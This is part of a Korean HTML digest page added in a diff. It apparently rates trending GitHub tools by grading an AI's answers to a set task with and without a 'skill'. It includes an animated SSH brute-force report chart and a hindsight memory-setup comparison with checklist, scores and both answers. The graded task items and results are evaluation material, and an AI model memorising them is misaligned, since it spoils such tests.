+       data-start=&quot;0&quot; data-duration=&quot;10&quot;
+       data-width=&quot;1920&quot; data-height=&quot;1080&quot;&gt;
+
+    &lt;div id=&quot;title&quot; class=&quot;clip scene&quot;
+         data-composition-id=&quot;title&quot;
+         data-composition-src=&quot;compositions/title.html&quot;
+         data-start=&quot;0&quot; data-duration=&quot;3&quot;
+         data-track-index=&quot;0&quot; data-track-kind=&quot;graphics&quot;&gt;&lt;/div&gt;
+
+    &lt;div id=&quot;chart&quot; class=&quot;clip scene&quot;
+         data-composition-id=&quot;chart&quot;
+         data-composition-src=&quot;compositions/chart.html&quot;
+         data-start=&quot;3&quot; data-duration=&quot;7&quot;
+         data-track-index=&quot;0&quot; data-track-kind=&quot;graphics&quot;&gt;&lt;/div&gt;
+  &lt;/div&gt;
+
+  &lt;script&gt;
+    window.__timelines = window.__timelines || {};
+    const tl = gsap.timeline({ paused: true });
+    window.__timelines[&quot;main&quot;] = tl;
+  &lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<h2><code>compositions/title.html</code> (0~3초)</h2>
+<pre><code class="language-html">&lt;template id=&quot;title-template&quot;&gt;
+  &lt;div id=&quot;root&quot; data-composition-id=&quot;title&quot; data-width=&quot;1920&quot; data-height=&quot;1080&quot;&gt;
+    &lt;style&gt;
+      #root { position: relative; width: 1920px; height: 1080px; background: #0b0f17;
+              color: #fff; font-family: Inter, sans-serif; }
+      #root .wrap { position: absolute; left: 192px; right: 192px; top: 108px; bottom: 108px;
+                    display: flex; flex-direction: column; justify-content: center; gap: 28px; }
+      #root .eyebrow { font-size: 32px; letter-spacing: 6px; color: #ff4d5e; font-weight: 700; }
+      #root h1 { margin: 0; font-size: 104px; line-height: 1.15; font-weight: 800; }
+      #root .sub { font-size: 40px; color: #9aa4b5; }
+      #root .rule { width: 160px; height: 8px; background: #ff4d5e; transform-origin: left center; }
+    &lt;/style&gt;
+
+    &lt;div class=&quot;wrap&quot; id=&quot;t-wrap&quot;&gt;
+      &lt;div class=&quot;eyebrow&quot; id=&quot;t-eyebrow&quot;&gt;SECURITY REPORT&lt;/div&gt;
+      &lt;div class=&quot;rule&quot; id=&quot;t-rule&quot;&gt;&lt;/div&gt;
+      &lt;h1 id=&quot;t-title&quot;&gt;SSH 무차별 대입&lt;br&gt;탐지 결과&lt;/h1&gt;
+      &lt;div class=&quot;sub&quot; id=&quot;t-sub&quot;&gt;로그인 실패 상위 3개 IP&lt;/div&gt;
+    &lt;/div&gt;
+
+    &lt;script&gt;
+      window.__timelines = window.__timelines || {};
+      const tl = gsap.timeline({ paused: true });
+      tl.fromTo(&quot;#t-eyebrow&quot;, { autoAlpha: 0, y: 24 }, { autoAlpha: 1, y: 0, duration: 0.6, ease: &quot;power3.out&quot; }, 0.2)
+        .fromTo(&quot;#t-rule&quot;, { scaleX: 0 }, { scaleX: 1, duration: 0.6, ease: &quot;power3.out&quot; }, 0.4)
+        .fromTo(&quot;#t-title&quot;, { autoAlpha: 0, y: 40 }, { autoAlpha: 1, y: 0, duration: 0.8, ease: &quot;power3.out&quot; }, 0.6)
+        .fromTo(&quot;#t-sub&quot;, { autoAlpha: 0, y: 24 }, { autoAlpha: 1, y: 0, duration: 0.6, ease: &quot;power3.out&quot; }, 1.2)
+        .to(&quot;#t-wrap&quot;, { autoAlpha: 0, duration: 0.4, ease: &quot;power2.in&quot; }, 2.5);
+      window.__timelines[&quot;title&quot;] = tl;
+    &lt;/script&gt;
+  &lt;/div&gt;
+&lt;/template&gt;
+</code></pre>
+<h2><code>compositions/chart.html</code> (3~10초)</h2>
+<p>막대 최대 길이를 1000px(=142회)로 두고 비율로 계산했습니다. 88회는 620px, 31회는 218px입니다.</p>
+<pre><code class="language-html">&lt;template id=&quot;chart-template&quot;&gt;
+  &lt;div id=&quot;root&quot; data-composition-id=&quot;chart&quot; data-width=&quot;1920&quot; data-height=&quot;1080&quot;&gt;
+    &lt;style&gt;
+      #root { position: relative; width: 1920px; height: 1080px; background: #0b0f17;
+              color: #fff; font-family: Inter, sans-serif; }
+      #root .wrap { position: absolute; left: 192px; right: 192px; top: 108px; bottom: 108px;
+                    display: flex; flex-direction: column; justify-content: center; gap: 72px; }
+      #root h2 { margin: 0; font-size: 64px; font-weight: 800; }
+      #root h2 span { display: block; margin-top: 12px; font-size: 30px; font-weight: 500; color: #9aa4b5; }
+      #root .row { display: flex; align-items: center; height: 88px; }
+      #root .ip { width: 340px; font-size: 38px; font-weight: 600; font-variant-numeric: tabular-nums; }
+      #root .track { width: 1000px; }
+      #root .bar { height: 64px; border-radius: 8px; transform-origin: left center; }
+      #root .b1 { width: 1000px; background: #ff4d5e; }
+      #root .b2 { width: 620px;  background: #ff8a4d; }
+      #root .b3 { width: 218px;  background: #ffc94d; }
+      #root .count { width: 196px; padding-left: 24px; box-sizing: border-box;
+                     font-size: 44px; font-weight: 800; font-variant-numeric: tabular-nums; }
+    &lt;/style&gt;
+
+    &lt;div class=&quot;wrap&quot;&gt;
+      &lt;h2 id=&quot;c-title&quot;&gt;IP별 SSH 로그인 실패 횟수&lt;span&gt;상위 3개 IP&lt;/span&gt;&lt;/h2&gt;
+
+      &lt;div&gt;
+        &lt;div class=&quot;row&quot; id=&quot;r1&quot;&gt;
+          &lt;div class=&quot;ip&quot;&gt;203.0.113.5&lt;/div&gt;
+          &lt;div class=&quot;track&quot;&gt;&lt;div class=&quot;bar b1&quot; id=&quot;bar1&quot;&gt;&lt;/div&gt;&lt;/div&gt;
+          &lt;div class=&quot;count&quot; id=&quot;n1&quot;&gt;0회&lt;/div&gt;
+        &lt;/div&gt;
+        &lt;div class=&quot;row&quot; id=&quot;r2&quot;&gt;
+          &lt;div class=&quot;ip&quot;&gt;198.51.100.7&lt;/div&gt;
+          &lt;div class=&quot;track&quot;&gt;&lt;div class=&quot;bar b2&quot; id=&quot;bar2&quot;&gt;&lt;/div&gt;&lt;/div&gt;
+          &lt;div class=&quot;count&quot; id=&quot;n2&quot;&gt;0회&lt;/div&gt;
+        &lt;/div&gt;
+        &lt;div class=&quot;row&quot; id=&quot;r3&quot;&gt;
+          &lt;div class=&quot;ip&quot;&gt;192.0.2.44&lt;/div&gt;
+          &lt;div class=&quot;track&quot;&gt;&lt;div class=&quot;bar b3&quot; id=&quot;bar3&quot;&gt;&lt;/div&gt;&lt;/div&gt;
+          &lt;div class=&quot;count&quot; id=&quot;n3&quot;&gt;0회&lt;/div&gt;
+        &lt;/div&gt;
+      &lt;/div&gt;
+    &lt;/div&gt;
+
+    &lt;script&gt;
+      window.__timelines = window.__timelines || {};
+      const tl = gsap.timeline({ paused: true });
+
+      tl.fromTo(&quot;#c-title&quot;, { autoAlpha: 0, y: 30 }, { autoAlpha: 1, y: 0, duration: 0.7, ease: &quot;power3.out&quot; }, 0.2);
+
+      [[&quot;1&quot;, 142], [&quot;2&quot;, 88], [&quot;3&quot;, 31]].forEach(([k, v], i) =&gt; {
+        const t = 1.0 + i * 0.35;
+        const o = { v: 0 };
+        const el = document.querySelector(&quot;#n&quot; + k);
+        tl.fromTo(&quot;#r&quot; + k + &quot; .ip&quot;, { autoAlpha: 0, x: -30 }, { autoAlpha: 1, x: 0, duration: 0.5, ease: &quot;power3.out&quot; }, t)
+          .fromTo(&quot;#bar&quot; + k, { scaleX: 0 }, { scaleX: 1, duration: 1.3, ease: &quot;power3.out&quot; }, t)
+          .to(o, { v: v, duration: 1.3, ease: &quot;power3.out&quot;,
+                   onUpdate: () =&gt; { el.textContent = Math.round(o.v) + &quot;회&quot;; } }, t);
+      });
+
+      // 6.0초 이후 마지막 상태 유지 (7초 장면 끝까지)
+      window.__timelines[&quot;chart&quot;] = tl;
+    &lt;/script&gt;
+  &lt;/div&gt;
+&lt;/template&gt;
+</code></pre>
+<h2>검증 및 렌더 명령</h2>
+<pre><code class="language-bash">cd ssh-report
+npx hyperframes check --json          # 오류 0개 확인
+npx hyperframes render --output out/ssh-bruteforce.mp4
+</code></pre>
+<ul>
+<li>기본 출력은 1920×1080, 30fps이며 길이는 루트의 <code>data-duration="10"</code> 으로 정해집니다.</li>
+<li>렌더에는 FFmpeg와 FFprobe가 필요합니다. <code>npx hyperframes doctor --json</code> 으로 확인할 수 있습니다.</li>
+<li>프로젝트가 아직 없다면 <code>npx hyperframes init ssh-report --skip-skills --skill=hyperframes</code> 로 만든 뒤 위 파일로 덮어쓰면 됩니다.</li>
+<li>번들 폰트 외의 글꼴을 쓰려면 <code>assets/fonts/</code> 에 파일을 두고 <code>@font-face</code> 로 지정해야 합니다. 위 코드는 Inter를 가정했으며, 번들 폰트 목록은 <code>references/format.md</code> 에서 확인하세요.</li>
+<li>CLI를 플러그인 방식으로 실행한다면 <code>npx hyperframes</code> 대신 <code>node &lt;SKILLS&gt;/hyperframes/scripts/plugin-cli.mjs</code> 를 사용하세요.</li>
+</ul></div></div></details><p class='src'><a href='https://github.com/heygen-com/hyperframes'>https://github.com/heygen-com/hyperframes</a></p></div></section><section class='detail' id='d10' role='dialog' aria-modal='true' aria-labelledby='h10'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>10위 · 앱 · Python</div><h2 id='h10'>hindsight<span class='own'>hindsightai</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>73.8k</b></span><span class='wk' title='이번 주 늘어난 스타'>+8.9k 이번 주</span></div></div><button class='pin' data-name='hindsightai/hindsight' data-kw='[&quot;hindsight&quot;, &quot;learns&quot;, &quot;memory&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>에이전트 메모리 서버와 클라이언트 라이브러리, 코딩 에이전트 연동을 묶은 MIT 오픈소스다. Docker 로 서버를 띄우고 LLM 공급자(25종 이상, 기존 Claude·ChatGPT·Copilot 구독 포함)를 설정한다. npx 설치기로 감지된 코딩 에이전트에 연결할 수 있다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>retain, recall, reflect 세 가지 연산</li><li>Docker, pip, Helm 설치 지원</li><li>npx @vectorize-io/hindsight-coding-agents install all 로 코딩 에이전트 연결</li><li>MCP 서버 제공</li><li>메모리 뱅크로 사용자·프로젝트별 분리</li><li>LongMemEval 벤치 결과를 README 에서 공개(자체 보고)</li></ul><div class='apply' data-name='hindsightai/hindsight'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>±0</b><span>차이 없음</span></div><div class='hl'>체크 3/4 → 3/4 (통과 수 같음), 출력 토큰 3,131 → 2,534</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:75%'></i></span><b>3/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:75%'></i></span><b>3/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>설치·연결 방법이 구체적인 명령으로 나온다</span><span class='dot y'>✓</span><span class='dot n'>✕</span><span class='chg down'>놓침</span><details><summary>근거</summary><p>스킬 없이: `claude mcp add memory -e MEMORY_FILE_PATH=$PWD/.agent-memory.json -- npx -y @modelcontextprotocol/server-memory`와 `.claude/settings.json`의 SessionStart 훅 JSON을 제시한다. 스킬 적용: &quot;플러그인이 이미 붙어 있습니다&quot;라며 설치 명령 없이 `hindsight-coding-agent-setup` 스킬로 진단하라고만 한다.</p></details></li><li><span>위 5가지 사실을 어떻게 저장(retain)하는지 구체적 예시가 있다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: `AGENTS.md`에 &quot;탐지 규칙: 자체 YAML 스키마&quot;, &quot;JSON Lines&quot;, &quot;pytest&quot;, &quot;allowlist.txt&quot;, &quot;IPv6 파싱 누락&quot;을 모두 적고 `docs/lessons.md`도 예시로 든다. 스킬 적용: `hindsight_ingest_document`의 title과 content에 5가지를 모두 넣는다.</p></details></li><li><span>새 세션 시작 때 어떻게 회상(recall)되는지 설명한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;세션 시작 시 `CLAUDE.md`/`AGENTS.md`가 컨텍스트에 자동 주입&quot;되고 SessionStart 훅이 `cat docs/lessons.md`를 실행한다. 스킬 적용: `autoInject` 모드 표(synthesis, thoughts, pages, recall, none)와 &quot;세션 첫 프롬프트에서 메모리 전체를 종합(reflect)해 주입&quot;을 설명한다.</p></details></li><li><span>필요한 서버·API 키·실행 환경 등 요구사항을 명시한다</span><span class='dot n'>✕</span><span class='dot y'>✓</span><span class='chg up'>새로 통과</span><details><summary>근거</summary><p>스킬 없이: &quot;기본 구성은 설치할 것이 없습니다&quot;라고만 하고, MCP 선택 구성에서 `npx`를 쓰면서도 Node 필요 여부는 적지 않으며 서버·API 키 언급이 없다. 스킬 적용: 플러그인 설치 상태, `writeTools: false` 문제, &quot;Prime Agent 0.10+는 훅이 없어서&quot; 수동 reflect가 필요하다는 점, 같은 레포 사용 조건을 적는다. 다만 서버·API 키는 스킬 적용 답도 다루지 않는다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>통과 수가 같아 이 과제만으로는 근거 없음</div><div><b>출력 길이 (비용 참고)</b>3,131 → 2,534 토큰 (-19%)</div><div><b>한계</b>스킬 쪽은 플러그인이 이미 설치됐다고 가정해 설치 명령이 없었고, 스킬 없는 쪽은 서버·키 요구사항이 없었음. 실제 서버 동작은 재지 못함. 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>메모리 지침이 있으면 코딩 에이전트가 세션 사이의 결정·선호·실수를 저장하고 다음 세션에서 꺼내 쓰는 방법이 구체적으로 나온다.</span><b>과제</b><span>탐지 스크립트 프로젝트의 5가지 사실을 세션 시작 때 자동 회상되게 하는 설치·저장·회상 방법을 낸다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>설치·연결 명령</li><li>5가지 사실의 저장 예시</li><li>새 세션 회상 방식</li><li>서버·API 키 등 요구사항</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것</span><b>측정 안 될 때</b><span>측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>보안 로그 탐지 스크립트 작업을 여러 세션에 걸쳐 한다. 세션마다 새로 시작해 같은 설명을 반복하고 있다. 기억해야 할 것: 규칙은 자체 YAML, 파서는 JSON Lines, 테스트는 pytest, 허용 IP 는 allowlist.txt, 지난번 실수는 IPv6 파싱 누락. 코딩 에이전트에 메모리를 붙여 세션 시작 때 이 내용이 자동으로 회상되게 하려면 무엇을 설치하고, 무엇을 저장하고, 어떻게 회상하는지 구체적으로 제시하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>코딩 에이전트 메모리 구성안</h1>
+<p>저장할 내용이 5가지뿐이라 벡터 DB나 별도 메모리 서비스는 과합니다. <strong>저장소에 커밋된 지침 파일을 세션 시작 때 자동 로드</strong>하는 방식이 가장 확실하고, 필요하면 MCP 메모리 서버를 덧붙이면 됩니다. 어떤 에이전트를 쓰시는지 몰라서 Claude Code 기준으로 쓰고, 나머지는 대응 파일명만 적었습니다. 직접 실행해 검증한 것은 아닙니다.</p>
+<h2>1. 설치할 것</h2>
+<p>기본 구성은 설치할 것이 없습니다.</p>
+<table>
+<thead>
+<tr>
+<th>에이전트</th>
+<th>세션 시작 시 자동 로드되는 파일</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Claude Code</td>
+<td><code>CLAUDE.md</code></td>
+</tr>
+<tr>
+<td>Codex CLI 등</td>
+<td><code>AGENTS.md</code></td>
+</tr>
+<tr>
+<td>Cursor</td>
+<td><code>.cursor/rules/*.mdc</code></td>
+</tr>
+</tbody>
+</table>
+<p>파일을 하나로 관리하려면 <code>AGENTS.md</code>를 원본으로 두고 <code>CLAUDE.md</code>에는 <code>@AGENTS.md</code> 한 줄만 넣습니다.</p>
+<h2>2. 저장할 것</h2>
+<p><strong><code>AGENTS.md</code></strong> (항상 로드되므로 짧게 유지)</p>
+<pre><code class="language-markdown"># 보안 로그 탐지 스크립트 — 프로젝트 메모리
+
+## 고정 규칙
+- 탐지 규칙: 자체 YAML 스키마 (`rules/*.yaml`). Sigma 등 외부 포맷 아님.
+- 파서 입력: JSON Lines (한 줄 = JSON 이벤트 1개). 줄 단위로 파싱, 깨진 줄은 건너뛰고 카운트.
+- 테스트: pytest. 코드 변경 후 `pytest -q` 실행하고 결과 보고.
+- 허용 IP: 저장소 루트 `allowlist.txt`. 코드에 하드코딩 금지.
+
+## 과거 실수 (반드시 확인)
+- IPv6 파싱 누락. IP 처리는 정규식 대신 `ipaddress` 모듈을 쓰고,
+  IPv4/IPv6/CIDR 케이스를 테스트에 포함할 것. allowlist 매칭도 IPv6 확인.
+
+@docs/lessons.md
+
+## 세션 종료 전
+- 새로 겪은 실수나 결정이 있으면 `docs/lessons.md`에 항목 추가.
+</code></pre>
+<p><strong><code>docs/lessons.md</code></strong> (append-only 교훈 로그)</p>
+<pre><code class="language-markdown"># Lessons
+## 2025-XX-XX IPv6 파싱 누락
+- 증상: IPv6 소스 주소 이벤트가 탐지/허용 판정에서 빠짐
+- 원인: IPv4 전용 정규식
+- 규칙: `ipaddress.ip_address()` 사용
+- 회귀 방지: tests/test_ipv6.py
+</code></pre>
+<p><strong><code>tests/test_ipv6.py</code></strong>: 가장 강한 메모리는 실패하는 테스트입니다. 지침을 무시해도 pytest가 잡아줍니다. IPv6 이벤트 파싱, IPv6 allowlist 매칭, 압축 표기(<code>::1</code>), IPv4-mapped(<code>::ffff:1.2.3.4</code>) 케이스를 넣으세요.</p>
+<h2>3. 회상 방식</h2>
+<p><strong>기본 (신뢰도 높음):</strong> 세션 시작 시 <code>CLAUDE.md</code>/<code>AGENTS.md</code>가 컨텍스트에 자동 주입됩니다. 모델의 판단에 의존하지 않습니다.</p>
+<p><strong>보강 (선택): SessionStart 훅</strong>으로 교훈 로그를 강제 주입합니다. <code>.claude/settings.json</code>:</p>
+<pre><code class="language-json">{
+  &quot;hooks&quot;: {
+    &quot;SessionStart&quot;: [
+      { &quot;hooks&quot;: [ { &quot;type&quot;: &quot;command&quot;, &quot;command&quot;: &quot;cat docs/lessons.md&quot; } ] }
+    ]
+  }
+}
+</code></pre>
+<p><strong>확장 (선택): MCP 메모리 서버.</strong> 교훈이 수십 개를 넘어 파일이 비대해지면 사용합니다.</p>
+<pre><code class="language-bash">claude mcp add memory -e MEMORY_FILE_PATH=$PWD/.agent-memory.json \
+  -- npx -y @modelcontextprotocol/server-memory
+</code></pre>
+<p><code>AGENTS.md</code>에 "세션 시작 시 memory 서버의 <code>search_nodes</code>로 'detection-script'를 조회하라"를 추가합니다. 다만 이 방식은 모델이 지시를 따라야 호출되므로 파일 로드보다 덜 확실합니다. 그래서 고정 규칙은 파일에, 누적 이력만 MCP에 두는 편이 좋습니다.</p>
+<h2>4. 검증</h2>
+<p>새 세션에서 아래처럼 물어보고, 설명 없이 정확히 답하는지 확인하세요.</p>
+<blockquote>
+<p>이 프로젝트의 규칙 포맷, 파서 입력 형식, 테스트 도구, 허용 IP 위치, 지난번 실수는?</p>
+</blockquote>
+<h2>운영 팁</h2>
+<ul>
+<li><code>AGENTS.md</code>는 50줄 이하로 유지하고, 세부 내용은 <code>docs/</code>로 분리해 <code>@</code> 임포트합니다.</li>
+<li>메모리 파일은 git에 커밋하면 버전 관리와 리뷰가 됩니다.</li>
+<li>허용 IP 같은 민감한 실제 값은 메모리 파일에 복사하지 말고 경로만 적으세요.</li>
+</ul></div><div class='col'><h4>스킬 적용</h4><h1>보안 로그 탐지 스크립트용 Hindsight 메모리 설정</h1>
+<h2>1. 설치</h2>
+<p>이 머신에는 <code>hindsight-coding-agents</code> 플러그인이 이미 붙어 있습니다. 세션 시작 시 🧠 배너와 <code>↳ memory bank "coding-agent::&lt;repo&gt;"</code> 줄이 보이면 추가 설치는 필요 없습니다. 배너가 안 보이면 플러그인 설치·설정 문제이므로 <code>hindsight-coding-agent-setup</code> 스킬로 진단해야 합니다.</p>
+<ul>
+<li>메모리는 <strong>레포 단위 뱅크</strong>에 쌓입니다. 워크트리는 메인 레포의 뱅크를 공유합니다. 이 작업은 항상 같은 레포에서 하세요.</li>
+<li>첫 오픈 때 최근 커밋 메시지와 코드베이스 조사로 뱅크가 자동 시드되고, 세션 시작마다 백그라운드에서 보강됩니다. 별도 ingest 명령은 없습니다.</li>
+</ul>
+<h2>2. 저장할 것</h2>
+<p>대화 자체는 세션 종료 시 자동 저장됩니다. 하지만 매번 반복하던 <strong>확정 규칙</strong>은 문서로 명시 저장하는 편이 회상 정확도가 높습니다. 에이전트에게 다음과 같이 요청하면 됩니다: "이걸 hindsight에 저장해줘".</p>
+<p>에이전트는 <code>hindsight_ingest_document</code>를 이렇게 호출합니다.</p>
+<ul>
+<li><strong>title</strong>: <code>보안 로그 탐지 스크립트 – 프로젝트 규약</code></li>
+<li><strong>content</strong>:
+  ```</li>
+<li>탐지 규칙: 자체 YAML 포맷으로 정의한다.</li>
+<li>파서: JSON Lines(한 줄 = 한 JSON 이벤트) 입력을 처리한다.</li>
+<li>테스트: pytest를 사용한다.</li>
+<li>허용 IP: allowlist.txt 에서 관리한다.</li>
+<li>과거 실수: IPv6 주소 파싱 누락. IP를 다루는 코드(파서, allowlist 비교,
+    규칙 매칭)는 IPv4와 IPv6 케이스를 모두 처리하고 테스트해야 한다.
+  ```</li>
+</ul>
+<p>보강할 점은 다음과 같습니다.</p>
+<ul>
+<li>새 기능이나 작업 단위를 시작할 때는 계획 합의 직후, 코드 작성 전에 <code>hindsight_capture_initiative(title, summary)</code>를 호출합니다. 계획이 크게 바뀌면 같은 <code>page_id</code>로 다시 호출해 같은 페이지를 갱신합니다.</li>
+<li><code>hindsight_ingest_document</code>와 <code>hindsight_capture_initiative</code>가 도구 목록에 없으면 <code>writeTools: false</code> 상태입니다. 이 경우 대화 자동 저장만 동작하므로 설정을 바꿔야 합니다.</li>
+</ul>
+<h2>3. 회상</h2>
+<p>회상은 자동이며, 방식은 <code>autoInject</code> 설정에 따라 달라집니다.</p>
+<table>
+<thead>
+<tr>
+<th>설정</th>
+<th>동작</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>기본(synthesis)</td>
+<td>세션 첫 프롬프트에서 메모리 전체를 종합(<code>reflect</code>)해 컨텍스트에 주입</td>
+</tr>
+<tr>
+<td><code>thoughts</code> (Claude Code, Codex)</td>
+<td>처음엔 주입 없음. 요청이나 작업이 기록된 결정과 관련될 때만 짧은 노트 전달</td>
+</tr>
+<tr>
+<td><code>pages</code></td>
+<td>페이지 검색 결과 주입</td>
+</tr>
+<tr>
+<td><code>recall</code></td>
+<td>회상된 observation 주입</td>
+</tr>
+<tr>
+<td><code>none</code></td>
+<td>주입 없음. 에이전트가 <code>hindsight_search_pages</code>로 먼저 찾고, 부족하면 <code>hindsight_reflect</code> 사용</td>
+</tr>
+</tbody>
+</table>
+<ul>
+<li><strong>첫 프롬프트에 작업 내용을 구체적으로 적으세요.</strong> 예: "탐지 규칙 YAML에 IP 매칭 조건 추가". 기본 모드에서는 이 프롬프트가 회상의 기준이 됩니다.</li>
+<li>Prime Agent 0.10+는 훅이 없어서 자동 주입이 없습니다. 세션 첫 동작으로 <code>hindsight_reflect</code>를 직접 호출해야 하고, 그 호출이 세션 저장 서버도 시작시킵니다.</li>
+<li>메모리가 답에 반영되면 에이전트가 <code>🧠 From Hindsight memory (&lt;page&gt;): …</code> 형태로 출처를 표시합니다.</li>
+</ul>
+<h2>4. 검증과 유지</h2>
+<ol>
+<li>새 세션에서 "이 프로젝트의 테스트 도구와 허용 IP 관리 방식은?"이라고 물어, pytest와 allowlist.txt가 나오는지 확인합니다.</li>
+<li>같은 방식으로 "과거에 놓친 파싱 문제는?"이라고 물어 IPv6 누락이 나오는지 확인합니다.</li>
+<li>메모리가 틀렸거나 오래됐다면(예: allowlist 파일명 변경) 에이전트에게 정정을 요청합니다. 에이전트는 <code>Correction: &lt;주제&gt;</code> 제목의 문서로 (기존 기억 → 현재 사실 → 확인 근거)를 저장하고, 최신 사실이 이전 기록보다 우선 회상됩니다.</li>
+</ol>
+<p>원하시면 위 규약 문서를 지금 바로 저장하겠다고 말씀해 주세요.</p></div></div></details><p class='src'><a href='https://github.com/hindsightai/hindsight'>https://github.com/hindsightai/hindsight</a></p></div></section></div><script>
+document.querySelectorAll('.ask button').forEach(b => b.addEventListener('click', async () => {
+  const box = b.closest('.ask'), r = box.querySelector('.r');
+  if (!location.protocol.startsWith('http')) { r.textContent = 'python prefs.py serve 로 열어야 보낼 수 있어요'; return; }
+  box.querySelectorAll('button').forEach(x => x.disabled = true); r.textContent = '처리 중…';
+  const res = await (await fetch('/api/digest', {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({date: document.body.dataset.date, send: b.dataset.send === '1'})})).json();
+  box.innerHTML = '<span class="r">' + res.msg + '</span>';
+}));
+const DATE = document.body.dataset.date, served = location.protocol.startsWith('http');
+function setApplied(box, on, msg) {
+  const go = box.querySelector('.go'), un = box.querySelector('.undo'), how = box.querySelector('.how');
+  go.textContent = on ? '적용됨' : '적용'; go.classList.toggle('done', on); go.disabled = on; un.hidden = !on;
+  if (msg !== undefined) how.textContent = msg;
+}
+if (served) fetch('/api/applied').then(r => r.json()).then(m => document.querySelectorAll('.apply').forEach(b => {
+  if (m[b.dataset.name] !== undefined) setApplied(b, true, m[b.dataset.name]);
+}));
+document.querySelectorAll('.apply button').forEach(b => b.addEventListener('click', async () => {
+  const box = b.parentElement, how = box.querySelector('.how'), name = box.dataset.name, undo = b.classList.contains('undo');
+  if (!served) { how.textContent = '터미널에서: python apply.py ' + DATE + ' "' + name + '"' + (undo ? ' --undo' : '') + '  (python prefs.py serve 로 열면 버튼으로 돼요)'; return; }
+  box.querySelectorAll('button').forEach(x => x.disabled = true); how.className = 'how'; how.textContent = undo ? '되돌리는 중…' : '설치하는 중…';
+  let res;
+  try { res = await (await fetch(undo ? '/api/undo' : '/api/apply', {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({date: DATE, name})})).json(); }
+  catch (_) { res = {ok: false, msg: '서버에 닿지 못했어요. python prefs.py serve 가 켜져 있는지 봐 주세요'}; }
+  box.querySelectorAll('button').forEach(x => x.disabled = false);
+  how.className = 'how ' + (res.ok ? 'ok' : 'err');
+  if (res.ok) setApplied(box, !!res.applied, res.msg); else { how.textContent = res.msg; setApplied(box, box.querySelector('.go').classList.contains('done')); how.textContent = res.msg; }
+}));
+document.querySelectorAll('.pin').forEach(b => b.addEventListener('click', async ev => {
+  ev.preventDefault(); ev.stopPropagation();
+  const name = b.dataset.name, on = !b.classList.contains('on');
+  const all = document.querySelectorAll('.pin[data-name="' + CSS.escape(name) + '"]');
+  all.forEach(x => { x.classList.toggle('on', on); x.setAttribute('aria-pressed', on); });
+  if (!served) return;
+  const r = await fetch('/api/pref', {method: 'POST', headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({cmd: on ? 'pin' : 'unpin', name, keywords: JSON.parse(b.dataset.kw || '[]')})});
+  if (!r.ok) all.forEach(x => { x.classList.toggle('on', !on); x.setAttribute('aria-pressed', !on); });
+}));
+if (served) fetch('/api/pinned').then(r => r.json()).then(list => document.querySelectorAll('.pin').forEach(x => {
+  const on = list.includes(x.dataset.name); x.classList.toggle('on', on); x.setAttribute('aria-pressed', on);
+}));
+</script></html>
